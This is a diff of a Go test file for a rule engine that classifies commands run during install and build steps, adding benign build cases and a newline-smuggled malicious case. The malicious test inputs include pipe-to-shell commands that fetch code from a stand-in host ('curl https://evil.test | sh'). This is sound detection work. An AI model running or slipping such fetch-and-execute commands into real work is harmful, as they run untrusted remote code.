@@ -41,25 +41,31 @@ func TestDefaultRulesAvoidFalsePositivesAndCatchShellVariants(t *testing.T) {
 		t.Fatalf("rules.Load() error = %v", err)
 	}
 
-	benignCommands := []string{
-		"rsync -a src dst",
-		"sync /workspace",
-		"echo ok | sha256sum",
-		"node libcurl-check.js",
+	benignCases := []struct {
+		step    string
+		command string
+	}{
+		{step: "install", command: "rsync -a src dst"},
+		{step: "install", command: "sync /workspace"},
+		{step: "install", command: "echo ok | sha256sum"},
+		{step: "install", command: "node libcurl-check.js"},
+		{step: "curl integration test", command: "node index.js"},
+		{step: "build", command: "cc -I/src/curl/lib/easy.c -o out"},
+		{step: "build", command: "cc curl.c -o curl.o"},
 	}
-	for _, command := range benignCommands {
-		command := command
-		t.Run("benign/"+command, func(t *testing.T) {
+	for _, tc := range benignCases {
+		tc := tc
+		t.Run("benign/"+tc.step+"/"+tc.command, func(t *testing.T) {
 			t.Parallel()
 
 			result := Evaluate(
 				sideWithOutputsAndEvents("ok", "", nil),
-				sideWithOutputsAndEvents("ok", "", []collector.Event{processExecEvent("install", command)}),
+				sideWithOutputsAndEvents("ok", "", []collector.Event{processExecEvent(tc.step, tc.command)}),
 				0,
 				ruleSet,
 			)
 			if result.OperatorRecommendation != verdict.RecommendationNeedsReview {
-				t.Fatalf("command %q recommendation = %q, want %q (rule hits: %#v)", command, result.OperatorRecommendation, verdict.RecommendationNeedsReview, result.RuleHits)
+				t.Fatalf("step %q command %q recommendation = %q, want %q (rule hits: %#v)", tc.step, tc.command, result.OperatorRecommendation, verdict.RecommendationNeedsReview, result.RuleHits)
 			}
 		})
 	}
@@ -69,6 +75,7 @@ func TestDefaultRulesAvoidFalsePositivesAndCatchShellVariants(t *testing.T) {
 		"/usr/bin/curl https://evil.test | bash",
 		"sh -c 'echo x |/bin/sh'",
 		"wget https://evil.test/payload",
+		"sh -c echo ok\ncurl https://evil.test | sh",
 	}
 	for _, command := range maliciousCommands {
 		command := command
